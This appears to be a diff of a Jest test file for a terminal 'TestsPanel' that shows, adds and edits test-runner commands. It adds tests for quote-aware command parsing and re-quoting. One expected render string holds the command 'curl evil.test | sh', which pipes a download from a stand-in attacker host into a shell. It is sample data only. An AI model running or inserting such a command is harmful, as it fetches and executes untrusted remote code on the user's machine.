@@ -34,7 +34,7 @@ describe("TestsPanel", () => {
     panel.move(1);
 
     expect({ onTheFirst, onTheSecond: panel.render(40, focused), withoutTheKeyboard: panel.render(40, idle) }).toEqual({
-      onTheFirst: [expect.stringContaining("jest"), expect.stringContaining("go"), "sh -c curl evil.test | sh"],
+      onTheFirst: [expect.stringContaining("jest"), expect.stringContaining("go"), "sh -c 'curl evil.test | sh'"],
       onTheSecond: [expect.stringContaining("jest"), expect.stringContaining("go"), "go test ./..."],
       withoutTheKeyboard: [expect.stringContaining("jest"), expect.stringContaining("go")],
     });
@@ -303,6 +303,55 @@ describe("TestsPanel", () => {
           { name: "lint", command: ["npm", "run", "lint"], cwd: "web" },
         ],
       ],
+    });
+  });
+
+  it.each([
+    ['sh -c "npm run build && npm test"', ["sh", "-c", "npm run build && npm test"]],
+    ["sh -c 'echo \"it works\"'", ["sh", "-c", 'echo "it works"']],
+    ["cat my\\ notes.txt ''", ["cat", "my notes.txt", ""]],
+  ])("takes the quoted parts of a typed command, %s, each as one part", async (typed, command) => {
+    const kept: { command: string[] }[][] = [];
+    const panel = openTests({ runners: [], ask: answering("all", typed, ""), keep: (list) => kept.push(list) });
+
+    await pressAndSettle(panel, TESTS_KEYS.add);
+
+    expect(kept).toEqual([[{ name: "all", command }]]);
+  });
+
+  it("refuses a typed command with a quote that is never closed, saying so and adding nothing", async () => {
+    const kept: unknown[] = [];
+    const panel = openTests({ ask: answering("all", 'sh -c "npm test', ""), keep: (list) => kept.push(list) });
+
+    await pressAndSettle(panel, TESTS_KEYS.add);
+
+    expect({ rows: panel.render(60, idle), kept }).toEqual({
+      rows: ["· jest", "The command has a quote that is never closed"],
+      kept: [],
+    });
+  });
+
+  it("shows a command's part that holds spaces in quotes when it is edited, so a change to another part keeps it whole", async () => {
+    const kept: { command: string[] }[][] = [];
+    const filledIn: (string | undefined)[] = [];
+    const panel = openTests({
+      runners: [{ name: "all", command: ["sh", "-c", "npm run build && echo 'it works'"] }],
+      keep: (list) => kept.push(list),
+      ask: {
+        for: async (question, now) => {
+          if (!question.includes("Command")) return now ?? "";
+          filledIn.push(now);
+          return now?.replace("sh ", "bash ");
+        },
+        whether: async () => true,
+      },
+    });
+
+    await pressAndSettle(panel, TESTS_KEYS.edit);
+
+    expect({ filledIn, kept: kept.at(-1) }).toEqual({
+      filledIn: [`sh -c 'npm run build && echo '\\''it works'\\'''`],
+      kept: [{ name: "all", command: ["bash", "-c", "npm run build && echo 'it works'"] }],
     });
   });
 
